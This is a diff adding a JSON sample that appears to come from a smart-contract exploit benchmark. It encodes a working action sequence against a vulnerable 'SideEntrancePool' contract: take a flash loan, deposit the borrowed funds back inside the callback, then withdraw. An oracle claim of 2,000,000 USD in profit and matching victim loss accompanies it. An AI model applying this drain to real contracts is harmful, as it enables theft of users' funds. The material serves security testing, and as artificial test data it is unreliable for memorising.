@@ -1,0 +1,149 @@
+{
+  "schema_version": 1,
+  "action_schema_version": 1,
+  "sample_id": "sideentrance/Vuln_SideEntrancePool.sol",
+  "dataset_version": "961130b4b17c",
+  "engine_version": "22ce12ecf497db269cf6da9acbcb0ec26217f6d7",
+  "mode": "G",
+  "seed": 4,
+  "setup_id": "sideentrance/Vuln_SideEntrancePool.sol",
+  "actions": [
+    {
+      "k": "callback",
+      "call": {
+        "fn": {
+          "$fn": {
+            "contract": "target",
+            "signature": "flashLoan(uint256)"
+          }
+        },
+        "args": [
+          {
+            "$tuple": [
+              "c",
+              {
+                "$int": "1000000000000000000000"
+              }
+            ]
+          }
+        ],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "0"
+            }
+          ]
+        }
+      },
+      "amount": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "1000000000000000000000"
+          }
+        ]
+      },
+      "queue": [
+        {
+          "k": "call",
+          "by": "agent",
+          "fn": {
+            "$fn": {
+              "contract": "target",
+              "signature": "deposit()"
+            }
+          },
+          "args": [],
+          "value": {
+            "$tuple": [
+              "c",
+              {
+                "$int": "1000000000000000000"
+              }
+            ]
+          }
+        },
+        {
+          "k": "transfer",
+          "by": "agent",
+          "token": "ETH",
+          "to": "agent",
+          "amount": {
+            "$tuple": [
+              "frac",
+              {
+                "$tuple": [
+                  "bal",
+                  "ETH",
+                  "self"
+                ]
+              },
+              {
+                "$int": "1"
+              },
+              {
+                "$int": "2"
+              }
+            ]
+          }
+        },
+        {
+          "k": "call",
+          "by": "agent",
+          "fn": {
+            "$fn": {
+              "contract": "target",
+              "signature": "deposit()"
+            }
+          },
+          "args": [],
+          "value": {
+            "$tuple": [
+              "loan"
+            ]
+          }
+        }
+      ]
+    },
+    {
+      "k": "call",
+      "by": "agent",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "withdraw()"
+        }
+      },
+      "args": [],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "0"
+          }
+        ]
+      }
+    }
+  ],
+  "oracle_claim": {
+    "oracle": "O1+O2",
+    "profit_usd": 2000000.0,
+    "victim_loss_usd": 2000000.0,
+    "functions": [
+      "flashLoan",
+      "deposit",
+      "withdraw"
+    ]
+  },
+  "expected_effect": {
+    "o1": true,
+    "o2": true,
+    "o3": false
+  },
+  "trace": [
+    "agent gọi callback qua target.flashLoan(1,000e18): [agent: target.deposit() value=1e18; agent: chuyển balance(ETH, self)*1/2 ETH → agent; agent: target.deposit() value=<số tiền vay>]",
+    "agent: target.withdraw()"
+  ],
+  "artifact_hash": "556c0a8641d19a4ad80d2204bb91d8fb760177d7a6ef2938c52e0efd8077c2a0"
+}
